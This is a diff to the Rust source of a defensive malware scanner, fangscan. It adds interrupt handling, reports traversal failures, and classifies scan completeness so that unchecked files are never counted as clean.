@@ -36,6 +36,26 @@ use std::thread;
 use std::time::{Duration, Instant};
 use unhide::{Lang, is_program, unhide};
 
+static INTERRUPTED: AtomicBool = AtomicBool::new(false);
+
+#[cfg(windows)]
+unsafe extern "system" {
+    fn SetConsoleCtrlHandler(handler: Option<unsafe extern "system" fn(u32) -> i32>, add: i32) -> i32;
+}
+
+#[cfg(windows)]
+unsafe extern "system" fn console_control(event: u32) -> i32 {
+    // Not handled, so Windows ends fangscan: closing the window, or a second Ctrl+C while files in progress are finished.
+    i32::from(matches!(event, 0 | 1) && !INTERRUPTED.swap(true, Relaxed))
+}
+
+fn install_interrupt_handler() {
+    #[cfg(windows)]
+    unsafe {
+        let _ = SetConsoleCtrlHandler(Some(console_control), 1);
+    }
+}
+
 /// (lowercase pattern, weight, meaning, MITRE ATT&CK technique or ""). Matched against script text and sandbox traces.
 type Rule = (&'static str, u32, &'static str, &'static str);
 const RULE_TABLE: &[Rule] = &[
@@ -487,19 +507,17 @@ fn main() {
     if roots.is_empty() {
         usage();
     }
-    // A mistyped path must not come back as "0 files, nothing found".
-    let missing: Vec<&PathBuf> = roots.iter().filter(|r| fs::symlink_metadata(r).is_err()).collect();
-    for root in &missing {
-        eprintln!("can't read {}", root.display());
-    }
-    if missing.len() == roots.len() {
-        std::process::exit(2);
-    }
+    // Discovery failures are recorded as incomplete inspection, including when every root is missing.
+    let mut traversal_issues = Vec::new();
     let _ = ASKED.set(if env::var_os("FANGSCAN_NEW").is_some() { Vec::new() } else { roots.clone() });
+    install_interrupt_handler();
     let start = Instant::now();
     let mut files = Vec::new();
     for root in &roots {
-        walk(root, &mut files);
+        walk(root, &mut files, &mut traversal_issues);
+    }
+    if live {
+        traversal_issues.iter().for_each(|(at, why)| println!("?{at}|{}", issue_message(why)));
     }
     clean_up();
     BIG_SCAN.store(files.len() > THOROUGH, Relaxed);
@@ -512,8 +530,9 @@ fn main() {
     let bytes = AtomicU64::new(0);
     let found = Mutex::new(Vec::new());
     // Files, or parts of them, that could not be fully checked: (where, why). Reported, never counted as clean.
-    let unchecked: Mutex<Vec<(String, String)>> = Mutex::new(Vec::new());
+    let unchecked: Mutex<Vec<(String, String)>> = Mutex::new(traversal_issues);
     let workers = thread::available_parallelism().map_or(4, |n| n.get());
+    let completed: Vec<AtomicBool> = (0..files.len()).map(|_| AtomicBool::new(false)).collect();
     // A parser that panics is reported as "could not check" for that one file; the default hook would print to the
     // console the app reads, so it only writes to stderr.
     std::panic::set_hook(Box::new(|info| eprintln!("internal error: {info}")));
@@ -522,7 +541,9 @@ fn main() {
             s.spawn(|| {
                 // Archives and documents, where the riskiest parsers are, are checked in a process of their own.
                 let mut parser = None;
-                while let Some(path) = files.get(next.fetch_add(1, Relaxed)) {
+                while !INTERRUPTED.load(Relaxed) {
+                    let index = next.fetch_add(1, Relaxed);
+                    let Some(path) = files.get(index) else { break };
                     if live {
                         // `next` runs past the end by one per worker.
                         println!(
@@ -541,7 +562,7 @@ fn main() {
                     let notes: Vec<(String, String)> = hits.iter().flat_map(|f| f.unchecked.iter().map(|why| (f.place(), why.clone()))).collect();
                     if live {
                         // Path and why, split by a character no Windows path can contain.
-                        notes.iter().for_each(|(at, why)| println!("?{at}|{why}"));
+                        notes.iter().for_each(|(at, why)| println!("?{at}|{}", issue_message(why)));
                     }
                     lock(&unchecked).extend(notes);
                     hits.retain(|f| f.score >= SUSPICIOUS);
@@ -567,6 +588,7 @@ fn main() {
                         hits.iter().for_each(|f| println!("!{}|{}|{}", f.path.display(), f.score, finding_json(f)));
                     }
                     lock(&found).extend(hits);
+                    completed[index].store(true, Relaxed);
                 }
             });
         }
@@ -574,9 +596,11 @@ fn main() {
 
     let mut found = found.into_inner().unwrap_or_else(|e| e.into_inner());
     let mut unchecked = unchecked.into_inner().unwrap_or_else(|e| e.into_inner());
+    unchecked.extend(interrupted_items(&files, &completed));
     unchecked.sort();
     unchecked.dedup();
     found.sort_by(|a, b| b.score.cmp(&a.score));
+    let completeness = completeness_counts(&files, &unchecked);
     for f in found.iter().filter(|_| !live) {
         let verdict = if f.score >= MALWARE { "LIKELY MALWARE" } else { "SUSPICIOUS" };
         println!("\n{verdict}  score {}  {}", f.score, f.place());
@@ -598,28 +622,37 @@ fn main() {
             }
         }
     }
-    if !live && !unchecked.is_empty() {
-        println!("\nNOT FULLY CHECKED ({}): these are not known to be clean", unchecked.len());
-        for (at, why) in unchecked.iter().take(200) {
-            println!("    {at}\n      - {why}");
+    // Kinds of file fangscan has no checks for are listed apart, so they can't bury a file it should have checked.
+    let (unsupported, failed): (Vec<_>, Vec<_>) = unchecked.iter().partition(|(_, why)| issue_status(why) == InspectionStatus::Unsupported);
+    for (title, items, shown) in [("NOT FULLY CHECKED", &failed, 200), ("NO CHECKS FOR THIS KIND OF FILE", &unsupported, 20)] {
+        if !live && !items.is_empty() {
+            println!("\n{title} ({}): these are not known to be clean", items.len());
+            items.iter().take(shown).for_each(|(at, why)| println!("    {at}\n      - {}", issue_message(why)));
+            if items.len() > shown {
+                println!("    and {} more", items.len() - shown);
+            }
         }
     }
     let malware = found.iter().filter(|f| f.score >= MALWARE).count();
     let (bytes, elapsed) = (bytes.load(Relaxed), start.elapsed());
     println!(
-        "\n{} files, {:.1} MB in {:.2?}: {} likely malware, {} suspicious, {} not fully checked",
+        "\n{} files discovered, {:.1} MB in {:.2?}: {} likely malware, {} suspicious, {} not fully checked",
         files.len(),
         bytes as f64 / 1e6,
         elapsed,
         malware,
         found.len() - malware,
-        unchecked.iter().map(|u| &u.0).collect::<BTreeSet<_>>().len(),
+        failed.iter().map(|u| &u.0).collect::<BTreeSet<_>>().len(),
+    );
+    println!(
+        "Inspection: {} fully scanned files; {} partial, {} not scanned, {} unsupported, {} failed inspection items",
+        completeness.fully_scanned_files, completeness.partially_scanned, completeness.not_scanned, completeness.unsupported, completeness.failed,
     );
     if SANDBOX_RUNS.load(Relaxed) > 0 {
         println!("JavaScript sandbox: {} runs, at most {} MB of memory in one", SANDBOX_RUNS.load(Relaxed), SANDBOX_PEAK.load(Relaxed) >> 20);
     }
     if let Some(out) = html {
-        if let Err(e) = fs::write(&out, dashboard(&roots, files.len(), bytes, elapsed, &found, &unchecked)) {
+        if let Err(e) = fs::write(&out, dashboard(&roots, &files, bytes, elapsed, &found, &unchecked)) {
             eprintln!("can't write {}: {e}", out.display());
             std::process::exit(2);
         }
@@ -650,11 +683,19 @@ fn techniques_json() -> String {
 
 fn finding_json(f: &Finding) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
+    let status = if f.unchecked.is_empty() { InspectionStatus::FullyScanned.key() } else { issue_key(&f.unchecked[0]) };
+    let statuses: BTreeSet<&str> = if f.unchecked.is_empty() {
+        BTreeSet::from([InspectionStatus::FullyScanned.key()])
+    } else {
+        f.unchecked.iter().map(|reason| issue_key(reason)).collect()
+    };
     format!(
-        r#"{{"path":{},"inside":{},"score":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{},"hash":{},"unchecked":{}}}"#,
+        r#"{{"path":{},"inside":{},"score":{},"inspection_status":{},"inspection_statuses":{},"reasons":{},"evidence":{},"chain":{},"triggers":{},"techniques":{},"indicators":{},"network":{},"touched":{},"hash":{},"unchecked":{}}}"#,
         json_str(&f.path.display().to_string()),
         json_str(&f.inside),
         f.score,
+        json_str(status),
+        list(statuses.iter().map(|status| json_str(status)).collect()),
         list(f.reasons.iter().map(|(w, why, _)| format!("[{w},{}]", json_str(why))).collect()),
         list(f.evidence.iter().map(|e| json_str(e)).collect()),
         list(f.chain.iter().map(|(step, line)| format!("[{},{}]", json_str(step), json_str(line))).collect()),
@@ -664,7 +705,7 @@ fn finding_json(f: &Finding) -> String {
         list(f.network.iter().map(|n| json_str(n)).collect()),
         list(f.touched.iter().map(|t| json_str(t)).collect()),
         json_str(&f.hash),
-        list(f.unchecked.iter().map(|u| json_str(u)).collect()),
+        list(f.unchecked.iter().map(|u| json_str(&issue_message(u))).collect()),
     )
 }
 
@@ -675,18 +716,26 @@ fn template() -> &'static str {
 }
 
 /// The HTML dashboard with this scan's results embedded as JSON.
-fn dashboard(roots: &[PathBuf], files: usize, bytes: u64, elapsed: Duration, found: &[Finding], unchecked: &[(String, String)]) -> String {
+fn dashboard(roots: &[PathBuf], files: &[PathBuf], bytes: u64, elapsed: Duration, found: &[Finding], unchecked: &[(String, String)]) -> String {
     let list = |items: Vec<String>| format!("[{}]", items.join(","));
     let findings = found.iter().map(finding_json).collect();
     let generated = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map_or(0, |d| d.as_secs());
+    let counts = completeness_counts(files, unchecked);
+    let complete = unchecked.is_empty();
     let data = format!(
-        r#"{{"roots":{},"files":{files},"bytes":{bytes},"seconds":{:.2},"generated":{generated},"malware":{MALWARE},"evasive":{},"techniques":{{{}}},"findings":{},"unchecked":{}}}"#,
+        r#"{{"roots":{},"files":{},"bytes":{bytes},"seconds":{:.2},"generated":{generated},"malware":{MALWARE},"evasive":{},"techniques":{{{}}},"findings":{},"unchecked":{},"completeness":{{"complete":{complete},"fully_scanned_files":{},"issues_by_status":{{"partially_scanned":{},"not_scanned":{},"unsupported":{},"failed":{}}}}}}}"#,
         list(roots.iter().map(|r| json_str(&r.display().to_string())).collect()),
+        files.len(),
         elapsed.as_secs_f64(),
         json_str(EVASIVE),
         techniques_json(),
         list(findings),
-        list(unchecked.iter().map(|(at, why)| format!("[{},{}]", json_str(at), json_str(why))).collect()),
+        list(unchecked.iter().map(|(at, why)| format!("[{},{}]", json_str(at), json_str(&issue_message(why)))).collect()),
+        counts.fully_scanned_files,
+        counts.partially_scanned,
+        counts.not_scanned,
+        counts.unsupported,
+        counts.failed,
     );
     template().replacen("__FANGSCAN_DATA__", &data, 1)
 }
@@ -706,19 +755,149 @@ fn clean_up() {
     }
 }
 
-/// Every regular file under `root`; symlinks and junctions are skipped so loops can't trap the walk.
-fn walk(root: &Path, out: &mut Vec<PathBuf>) {
+/// Every regular file under `root`; enumeration failures and deliberately skipped paths are reported.
+fn walk(root: &Path, out: &mut Vec<PathBuf>, issues: &mut Vec<(String, String)>) {
+    walk_with(root, out, issues, |path| fs::read_dir(path).map(|entries| entries.map(|entry| entry.map(|e| e.path())).collect()));
+}
+
+fn walk_with(
+    root: &Path,
+    out: &mut Vec<PathBuf>,
+    issues: &mut Vec<(String, String)>,
+    mut read_directory: impl FnMut(&Path) -> std::io::Result<Vec<std::io::Result<PathBuf>>>,
+) {
     let mut stack = vec![root.to_path_buf()];
     while let Some(path) = stack.pop() {
-        let Ok(meta) = fs::symlink_metadata(&path) else { continue };
+        if INTERRUPTED.load(Relaxed) {
+            issues.push((path.display().to_string(), "not scanned: scan interrupted during root discovery".into()));
+            issues.extend(stack.drain(..).map(|p| (p.display().to_string(), "not scanned: scan interrupted during root discovery".into())));
+            break;
+        }
+        let meta = match fs::symlink_metadata(&path) {
+            Ok(meta) => meta,
+            Err(e) => {
+                issues.push((path.display().to_string(), format!("not scanned: cannot inspect path: {e}")));
+                continue;
+            }
+        };
         if meta.is_dir() {
-            if let Ok(entries) = fs::read_dir(&path) {
-                stack.extend(entries.flatten().map(|e| e.path()));
+            match read_directory(&path) {
+                Ok(entries) => {
+                    for entry in entries {
+                        match entry {
+                            Ok(entry) => stack.push(entry),
+                            Err(e) => issues.push((path.display().to_string(), format!("not scanned: cannot enumerate directory entry: {e}"))),
+                        }
+                    }
+                }
+                Err(e) => issues.push((path.display().to_string(), format!("not scanned: cannot enumerate directory: {e}"))),
             }
         } else if meta.is_file() {
             out.push(path);
+        } else if meta.file_type().is_symlink() {
+            issues.push((path.display().to_string(), "unsupported: symbolic links and junctions are deliberately not followed".into()));
+        } else {
+            issues.push((path.display().to_string(), "unsupported: not a regular file or directory".into()));
         }
     }
+}
+
+/// Completeness describes inspection coverage, never a malware verdict.
+/// Fully scanned means every configured check for the recognized format completed; it does not prove a file safe.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+enum InspectionStatus {
+    FullyScanned,
+    PartiallyScanned,
+    NotScanned,
+    Unsupported,
+    Failed,
+}
+
+impl InspectionStatus {
+    fn key(self) -> &'static str {
+        match self {
+            Self::FullyScanned => "fully_scanned",
+            Self::PartiallyScanned => "partially_scanned",
+            Self::NotScanned => "not_scanned",
+            Self::Unsupported => "unsupported",
+            Self::Failed => "failed",
+        }
+    }
+
+    fn label(self) -> &'static str {
+        match self {
+            Self::FullyScanned => "fully scanned",
+            Self::PartiallyScanned => "partially scanned",
+            Self::NotScanned => "not scanned",
+            Self::Unsupported => "unsupported",
+            Self::Failed => "failed",
+        }
+    }
+}
+
+fn issue_status(reason: &str) -> InspectionStatus {
+    if reason.starts_with("only partly checked:")
+        || reason.starts_with("partially scanned:")
+        || reason.contains("timed out")
+        || reason.contains("static checks only")
+        || reason.contains("only partly seen")
+    {
+        InspectionStatus::PartiallyScanned
+    } else if reason.starts_with("not scanned:") {
+        InspectionStatus::NotScanned
+    } else if reason.starts_with("unsupported:") {
+        InspectionStatus::Unsupported
+    } else {
+        InspectionStatus::Failed
+    }
+}
+
+fn issue_label(reason: &str) -> &'static str {
+    issue_status(reason).label()
+}
+
+fn issue_key(reason: &str) -> &'static str {
+    issue_status(reason).key()
+}
+
+fn issue_message(reason: &str) -> String {
+    if ["partially scanned:", "not scanned:", "unsupported:", "failed:"].iter().any(|prefix| reason.starts_with(prefix)) {
+        reason.to_string()
+    } else {
+        format!("{}: {reason}", issue_label(reason))
+    }
+}
+
+struct CompletenessCounts {
+    fully_scanned_files: usize,
+    partially_scanned: usize,
+    not_scanned: usize,
+    unsupported: usize,
+    failed: usize,
+}
+
+fn completeness_counts(files: &[PathBuf], issues: &[(String, String)]) -> CompletenessCounts {
+    let incomplete: BTreeSet<String> = issues.iter().map(|(at, _)| at.split(" > ").next().unwrap_or(at).to_string()).collect();
+    let fully_scanned_files = files.iter().filter(|file| !incomplete.contains(&file.display().to_string())).count();
+    let mut counts = CompletenessCounts { fully_scanned_files, partially_scanned: 0, not_scanned: 0, unsupported: 0, failed: 0 };
+    for (_, reason) in issues {
+        match issue_key(reason) {
+            "partially_scanned" => counts.partially_scanned += 1,
+            "not_scanned" => counts.not_scanned += 1,
+            "unsupported" => counts.unsupported += 1,
+            _ => counts.failed += 1,
+        }
+    }
+    counts
+}
+
+fn interrupted_items(files: &[PathBuf], completed: &[AtomicBool]) -> Vec<(String, String)> {
+    files
+        .iter()
+        .enumerate()
+        .filter(|(index, _)| !completed[*index].load(Relaxed))
+        .map(|(_, path)| (path.display().to_string(), "not scanned: scan interrupted before this file was reached".into()))
+        .collect()
 }
 
 /// How many ZIPs inside each other are opened, unless settings.txt says otherwise (10 at most).
@@ -783,7 +962,9 @@ fn scan_zip(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Vec<Finding> {
     static DEPTH: OnceLock<usize> = OnceLock::new();
     let max_depth = *DEPTH.get_or_init(|| local::setting("zip-depth", ZIP_DEPTH).min(10));
     if max_depth == 0 && !is_document(&path.to_string_lossy()) {
-        return Vec::new();
+        let mut f = Finding { path: path.to_path_buf(), ..Finding::default() };
+        f.unchecked.push("not scanned: archive inspection is disabled by the zip-depth setting".into());
+        return vec![f];
     }
     let mut z =
         Unzip { dir, max_depth, too_deep: false, files: 0, budget: MAX_UNPACKED, passwords: passwords(), tries: 2000, sandbox, bytes, found: Vec::new() };
@@ -803,14 +984,40 @@ fn scan_zip(path: &Path, sandbox: bool, bytes: &AtomicU64) -> Vec<Finding> {
     for f in &mut z.found {
         f.path = path.to_path_buf();
     }
-    z.found.sort_by(|a, b| b.score.cmp(&a.score));
-    // Notes about what could not be checked are kept whatever their score.
-    let mut kept = 0;
-    z.found.retain(|f| {
-        kept += 1;
-        kept <= 50 || !f.unchecked.is_empty()
-    });
-    z.found
+    shorten(z.found, path)
+}
+
+/// The worst findings in an archive, and a bounded number of notes about what could not be checked in it: whoever made
+/// the archive chooses how many files are in it, and must not be able to bury a finding under them.
+fn shorten(mut found: Vec<Finding>, path: &Path) -> Vec<Finding> {
+    const FLAGGED: usize = 50;
+    const NOTES: usize = 20;
+    found.sort_by(|a, b| b.score.cmp(&a.score));
+    let mut kept = Vec::new();
+    let mut notes: Vec<(InspectionStatus, usize)> = Vec::new();
+    for f in found {
+        if f.score >= SUSPICIOUS && kept.len() < FLAGGED {
+            kept.push(f);
+            continue;
+        }
+        // A file that should have been checked is never counted among those fangscan has no checks for.
+        let statuses = || f.unchecked.iter().map(|why| issue_status(why));
+        let Some(status) = statuses().find(|s| *s != InspectionStatus::Unsupported).or_else(|| statuses().next()) else { continue };
+        let at = notes.iter().position(|n| n.0 == status).unwrap_or_else(|| {
+            notes.push((status, 0));
+            notes.len() - 1
+        });
+        notes[at].1 += 1;
+        if notes[at].1 <= NOTES {
+            kept.push(f);
+        }
+    }
+    for (status, n) in notes.into_iter().filter(|n| n.1 > NOTES) {
+        let mut f = Finding { path: path.to_path_buf(), ..Finding::default() };
+        f.unchecked.push(format!("{}: {} more files in it, not listed one by one", status.label(), n - NOTES));
+        kept.push(f);
+    }
+    kept
 }
 
 /// What malware in locked ZIPs is usually locked with, so that people can open it and mail scanners can't.
@@ -906,6 +1113,7 @@ impl Unzip<'_> {
             if !names.is_empty() {
                 let mut f = Finding { inside: prefix.trim_end_matches(" > ").to_string(), ..Finding::default() };
                 f.add(3, reason, technique);
+                f.unchecked.push(format!("not scanned: {reason}"));
                 names.truncate(8);
                 f.evidence = names;
                 self.found.push(f);
@@ -928,6 +1136,9 @@ impl Unzip<'_> {
     fn document(&mut self, file: &mut archive::Source, path: &Path, name: &str, all: &mut Contents) {
         let size = file.length();
         if size > MAX_ENTRY as u64 {
+            let mut f = Finding { inside: all.prefix.trim_end_matches(" > ").to_string(), ..Finding::default() };
+            f.unchecked.push(format!("only partly checked: document exceeds the {} MB parser limit", MAX_ENTRY >> 20));
+            all.hits.push((f, false));
             return;
         }
         let start = archive::piece(file, 0, 1024).unwrap_or_default();
@@ -1001,7 +1212,7 @@ impl Unzip<'_> {
             for (name, data) in seen.files {
                 let name = archive::clean(&name);
                 let before = all.hits.len();
-                self.one(all, &name, &data, false);
+                self.one(all, &name, &data, false, Some(data.len() as u64));
                 if What::of(&name).runs || is_program(&data) {
                     if all.hits.len() == before {
                         all.hits.push((Finding { inside: format!("{}{name}", all.prefix), ..Finding::default() }, false));
@@ -1031,7 +1242,8 @@ impl Unzip<'_> {
                 if part(item).is_none() && size <= MAX_FOLDER {
                     all.miss(&item.name);
                 }
-                self.one(all, &item.name, part(item).unwrap_or_default(), false);
+                let data = part(item).unwrap_or_default();
+                self.one(all, &item.name, data, false, Some(item.size as u64));
             }
         }
     }
@@ -1052,6 +1264,9 @@ impl Unzip<'_> {
                 if !is.known() || is.lure && !is.document && local::lists().bad.is_empty() { archive::read(file, entry, HEADER as usize) } else { None };
             let program = start.as_ref().is_some_and(|d| is_program(d));
             if !is.known() && !program {
+                let mut f = Finding { inside: format!("{}{}", all.prefix, entry.name), ..Finding::default() };
+                f.unchecked.push("unsupported: this archive entry has no content inspector".into());
+                all.hits.push((f, false));
                 continue;
             }
             let data = if self.budget == 0 {
@@ -1072,7 +1287,7 @@ impl Unzip<'_> {
             }
             let data = data.unwrap_or_default();
             self.budget = self.budget.saturating_sub(data.len() as u64);
-            self.one(all, &entry.name, &data, guessed);
+            self.one(all, &entry.name, &data, guessed, Some(entry.size));
         }
     }
 
@@ -1094,7 +1309,7 @@ impl Unzip<'_> {
             };
             if f.unreadable {
                 all.miss(&f.name);
-                self.one(all, &f.name, &[], false);
+                self.one(all, &f.name, &[], false, Some(f.size));
                 continue;
             }
             let is = What::of(&f.name);
@@ -1107,7 +1322,7 @@ impl Unzip<'_> {
             }
             // Only the start of a big program: its name still gets checked.
             let data = if whole && (data.len() as u64) < f.size { &[] } else { data.as_slice() };
-            self.one(all, &f.name, data, false);
+            self.one(all, &f.name, data, false, Some(f.size));
         }
     }
 
@@ -1145,7 +1360,7 @@ impl Unzip<'_> {
                         } else if folder.size <= MAX_FOLDER {
                             all.miss(&item.name)
                         }
-                        self.one(all, &item.name, &[], false); // its name may tell enough
+                        self.one(all, &item.name, &[], false, Some(item.size)); // its name may tell enough
                     }
                     continue;
                 }
@@ -1154,7 +1369,7 @@ impl Unzip<'_> {
             let part = |item: &sevenzip::Item| item.place.and_then(|(_, at)| data.get(at as usize..(at + item.size) as usize)).unwrap_or_default();
             items.iter().filter(|i| i.name.to_ascii_lowercase().ends_with(".txt")).take(20).for_each(|i| self.note(&i.name, part(i)));
             for item in items {
-                self.one(all, &item.name, part(item), guessed);
+                self.one(all, &item.name, part(item), guessed, Some(item.size));
             }
         }
     }
@@ -1204,7 +1419,7 @@ impl Unzip<'_> {
                 if name.to_ascii_lowercase().ends_with(".txt") {
                     self.note(name, data);
                 }
-                self.one(all, name, data, guessed && list.items[i].locked);
+                self.one(all, name, data, guessed && list.items[i].locked, Some(list.items[i].size));
             });
         }
         for (i, item) in list.items.iter().enumerate().filter(|(i, _)| !seen[*i]) {
@@ -1213,7 +1428,7 @@ impl Unzip<'_> {
             } else if pick[i] && item.whole {
                 all.miss(&item.name);
             }
-            self.one(all, &item.name, &[], false);
+            self.one(all, &item.name, &[], false, Some(item.size));
         }
     }
 
@@ -1248,15 +1463,22 @@ impl Unzip<'_> {
     }
 
     /// Checks one file of an archive.
-    fn one(&mut self, all: &mut Contents, full_name: &str, data: &[u8], guessed: bool) {
+    fn one(&mut self, all: &mut Contents, full_name: &str, data: &[u8], guessed: bool, expected_size: Option<u64>) {
         let is = What::of(full_name);
         if !is.known() && !is_program(data) {
+            let mut f = Finding { inside: format!("{}{full_name}", all.prefix), ..Finding::default() };
+            f.unchecked.push("unsupported: this archive entry has no content inspector".into());
+            all.hits.push((f, false));
             return;
         }
         self.files += 1;
         let copy = self.dir.join(self.files.to_string());
-        if let Some(mut f) = scan_as(&copy, Some(data), &is.name, self.sandbox, self.bytes).filter(|f| f.score > 0 || !f.unchecked.is_empty()) {
+        let short = expected_size.is_some_and(|size| size > data.len() as u64);
+        if let Some(mut f) = scan_as(&copy, Some(data), &is.name, self.sandbox, self.bytes).filter(|f| f.score > 0 || !f.unchecked.is_empty() || short) {
             f.inside = format!("{}{full_name}", all.prefix);
+            if short {
+                f.unchecked.push(format!("only partly checked: read {} of {} archive-entry bytes", data.len(), expected_size.unwrap()));
+            }
             if guessed {
                 f.add(2, "locked to keep scanners out, with a password that is easy to find", "T1027");
             }
@@ -1274,6 +1496,7 @@ impl Unzip<'_> {
             self.too_deep = true;
             let mut f = Finding { inside: format!("{}{full_name}", all.prefix), ..Finding::default() };
             f.add(3, "more archives inside each other than fangscan opens", "T1027");
+            f.unchecked.push("partially scanned: nested archive exceeded the configured inspection depth".into());
             self.found.push(f);
         }
     }
@@ -1377,15 +1600,31 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     let limit = if SCRIPT_EXTS.contains(&ext) { MAX_READ } else { HEADER };
     let mut buf = Vec::new();
     let mut f = Finding { path: path.to_path_buf(), ..Finding::default() };
+    let mut size = data.map(|d| d.len() as u64).unwrap_or(0);
     if let Some(d) = data {
         buf.extend_from_slice(&d[..d.len().min(limit as usize)]);
-    } else if let Err(e) = fs::File::open(path).and_then(|f| f.take(limit).read_to_end(&mut buf)) {
-        // Its name can still be judged, which needs no contents.
-        buf.clear();
-        if is_infected(&e) {
-            f.add(5, BLOCKED, "");
-        } else {
-            f.unchecked.push(format!("could not be read: {e}"));
+    } else {
+        match fs::File::open(path) {
+            Ok(file) => {
+                match file.metadata() {
+                    Ok(meta) => size = meta.len(),
+                    Err(e) => f.unchecked.push(format!("could not be read: metadata failed: {e}")),
+                }
+                if let Err(e) = file.take(limit).read_to_end(&mut buf) {
+                    // Its name can still be judged, which needs no contents.
+                    buf.clear();
+                    if is_infected(&e) {
+                        f.add(5, BLOCKED, "");
+                    }
+                    f.unchecked.push(format!("could not be read: {e}"));
+                }
+            }
+            Err(e) => {
+                if is_infected(&e) {
+                    f.add(5, BLOCKED, "");
+                }
+                f.unchecked.push(format!("could not be read: {e}"));
+            }
         }
     }
     // Writes `data` out. False if the antivirus objected, or took the file away right after.
@@ -1395,9 +1634,21 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         Some(Err(e)) => !is_infected(&e),
     };
     bytes.fetch_add(buf.len() as u64, Relaxed);
-    let size = data.map_or_else(|| fs::metadata(path).map_or(0, |m| m.len()), |d| d.len() as u64);
     if limit == MAX_READ && size > MAX_READ {
         f.unchecked.push(format!("only partly checked: scripts are read up to {} MB", MAX_READ >> 20));
+    }
+    let supported = SCRIPT_EXTS.contains(&ext)
+        || PROGRAM_EXTS.contains(&ext)
+        || RUNNABLE_EXTS.contains(&ext)
+        || is_program(&buf)
+        || is_archive(file_name)
+        || is_document(file_name);
+    let plain = ["txt", "csv"].contains(&ext);
+    if !supported && !plain {
+        f.unchecked
+            .push(format!("unsupported: no content inspection is implemented for {} files", if ext.is_empty() { "such".into() } else { format!(".{ext}") }));
+    } else if !supported && size > buf.len() as u64 {
+        f.unchecked.push(format!("unsupported: .{ext} files are only looked at as far as their first {HEADER} bytes"));
     }
 
     let web = WEB_EXTS.contains(&ext);
@@ -1422,6 +1673,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
     // Whatever it is called: malware drops programs as .dat or .tmp too. One from an archive is only written to disk
     // when Windows has a signature to verify on it.
     let program = is_program(&buf);
+    let mut read = buf.len() as u64;
     let in_memory = if program { data.and_then(program::examine_unsigned) } else { None };
     if program && in_memory.is_none() && !allowed() {
         add(&mut f, 5, BLOCKED.into(), "");
@@ -1433,7 +1685,12 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
         }
         seen.texts.iter().for_each(|text| indicators(text, &mut f.indicators));
         f.evidence = seen.evidence;
+        read = read.max(seen.read);
         f.unchecked.extend(seen.unchecked);
+    }
+    // Last, as a program is read further by its own checks. Those say so themselves when they stop early.
+    if supported && limit == HEADER && size > read && f.unchecked.is_empty() && !is_archive(file_name) && !is_document(file_name) {
+        f.unchecked.push(format!("only partly checked: content inspection read {read} of {size} bytes"));
     }
     if name.contains('\u{202e}') {
         add(&mut f, 5, "right-to-left override character hides the real extension".into(), "T1036.002");
@@ -1616,7 +1873,12 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                         }
                         f.evidence.splice(0..0, lines.iter().map(|line| format!("real PC only: {line}")));
                         // Eleven more JVMs per file: in a scan of thousands of files, that is left for a scan of the file itself.
-                        f.triggers = if BIG_SCAN.load(Relaxed) { vec![NOT_LOOKED_FOR] } else { find_triggers(path, file_name, &hidden) };
+                        if BIG_SCAN.load(Relaxed) {
+                            f.triggers = vec![NOT_LOOKED_FOR];
+                            f.unchecked.push("partially scanned: detailed evasion-trigger profiling is skipped in large scans".into());
+                        } else {
+                            f.triggers = find_triggers(path, file_name, &hidden);
+                        }
                     }
                     f.chain = pc.chain();
                 }
@@ -1911,11 +2173,8 @@ fn sandbox() -> Option<&'static Sandbox> {
                 for part in parts.iter().chain([&converter]).map(PathBuf::as_path).chain(java_root) {
                     let _ = contain::grant_read(part);
                 }
-                // Build outputs and runtimes may sit below directories an AppContainer cannot traverse by default.
-                // Grant only FILE_TRAVERSE on each ancestor; the files and runtime folders above get read access.
-                for parent in parts.iter().chain([&converter]).map(PathBuf::as_path).chain(java_root).flat_map(|path| path.ancestors().skip(1)) {
-                    let _ = contain::grant_traverse(parent);
-                }
+                // Nothing on the folders above them: an AppContainer passes through those anyway (it keeps
+                // SeChangeNotifyPrivilege), and changing one makes Windows rewrite the permissions of all it holds.
             }
             Some(Sandbox { java, classpath: env::join_paths(parts).ok()?, converter })
         })
@@ -1989,8 +2248,8 @@ fn detonate(path: &Path, file_name: &str, profile: &str) -> Result<String, Strin
     let _ = writer.join();
     let mut trace = String::from_utf8_lossy(&reader.join().unwrap_or_default()).into_owned();
     if profile == "convert" {
-        // Half a conversion, or one cut off by a limit, is no use: the caller keeps the original.
-        return if status == Some(0) { Ok(trace) } else { Err("could not rewrite modern JavaScript in time".into()) };
+        // Half a conversion, none, or one cut off by a limit, is no use: the caller keeps the original.
+        return if status == Some(0) && !trace.trim().is_empty() { Ok(trace) } else { Err("could not rewrite modern JavaScript".into()) };
     }
     match status {
         None => trace.push_str(&format!("{TIMED_OUT}\n")),
@@ -2069,6 +2328,82 @@ fn snippet(line: &str, at: usize) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn traversal_reports_inaccessible_directories_and_continues_siblings() {
+        let root = temp_dir("walk-denied");
+        let denied = root.join("denied");
+        fs::create_dir_all(&denied).unwrap();
+        fs::write(root.join("visible.txt"), b"ordinary text").unwrap();
+        let mut files = Vec::new();
+        let mut issues = Vec::new();
+        walk_with(&root, &mut files, &mut issues, |path| {
+            if path == denied {
+                return Err(std::io::Error::from(std::io::ErrorKind::PermissionDenied));
+            }
+            let mut entries: Vec<_> = fs::read_dir(path)?.map(|entry| entry.map(|e| e.path())).collect();
+            if path == root {
+                entries.push(Err(std::io::Error::from(std::io::ErrorKind::PermissionDenied)));
+            }
+            Ok(entries)
+        });
+        assert!(files.iter().any(|path| path.ends_with("visible.txt")));
+        assert!(issues.iter().any(|(path, why)| path == &denied.display().to_string() && why.starts_with("not scanned:")));
+        assert!(issues.iter().any(|(path, why)| path == &root.display().to_string() && why.contains("directory entry")));
+        assert!(issues.iter().all(|(_, why)| issue_key(why) == "not_scanned"));
